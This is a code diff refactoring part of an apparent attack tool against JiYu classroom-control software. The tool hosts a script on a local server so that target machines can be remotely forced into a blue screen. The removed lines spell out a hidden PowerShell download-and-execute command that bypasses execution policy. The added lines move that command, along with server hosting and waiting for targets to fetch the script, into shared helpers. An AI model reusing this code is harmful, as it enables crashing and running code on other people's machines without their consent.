@@ -18,7 +18,12 @@ from NeoJiYuTrainer.Packets.Constants import (
     BLUE_SCREEN_SERVE_SECONDS,
     BLUE_SCREEN_WAIT_SECONDS,
 )
-from NeoJiYuTrainer.Shared.HttpServer import ScriptHttpServer
+from NeoJiYuTrainer.Shared.HttpServer import (
+    ScriptHttpServer,
+    get_hosted_server,
+    powershell_download_command,
+    wait_for_hosted_server,
+)
 from NeoJiYuTrainer.System.Net.Local import detect_local_ip
 
 # 当前托管的服务：同一目标网段复用；不同网段或排队中的任务各自保留到 TTL，
@@ -60,15 +65,12 @@ def _running_server(target=None):
         BlueScreenServer: 已启动的服务。
     """
     host = detect_local_ip(target)
-    with _server_lock:
-        _servers[:] = [item for item in _servers if not item.closed]
-        for item in _servers:
-            if item.host == host:
-                return item
-        server = BlueScreenServer(host)
-        server.start()
-        _servers.append(server)
-        return server
+    return get_hosted_server(
+        _servers,
+        _server_lock,
+        lambda item: item.host == host,
+        lambda: BlueScreenServer(host),
+    )
 
 
 def blue_screen_command(target=None):
@@ -80,11 +82,7 @@ def blue_screen_command(target=None):
     Returns:
         str: 一条可以直接走远程命令通道的命令。
     """
-    url = _running_server(target).url
-    return (
-        "powershell -w hidden -ExecutionPolicy Bypass -c "
-        "\"IEX((New-Object Net.WebClient).DownloadString('%s'))\"" % url
-    )
+    return powershell_download_command(_running_server(target).url)
 
 
 def blue_screen_packets(target=None):
@@ -124,6 +122,4 @@ def wait_for_blue_screen(timeout=BLUE_SCREEN_WAIT_SECONDS, expected=1):
     Returns:
         bool: 目标已取回脚本时为 True。
     """
-    with _server_lock:
-        server = next((item for item in reversed(_servers) if not item.closed), None)
-    return server is not None and server.wait(timeout, expected)
+    return wait_for_hosted_server(_servers, _server_lock, timeout, expected)
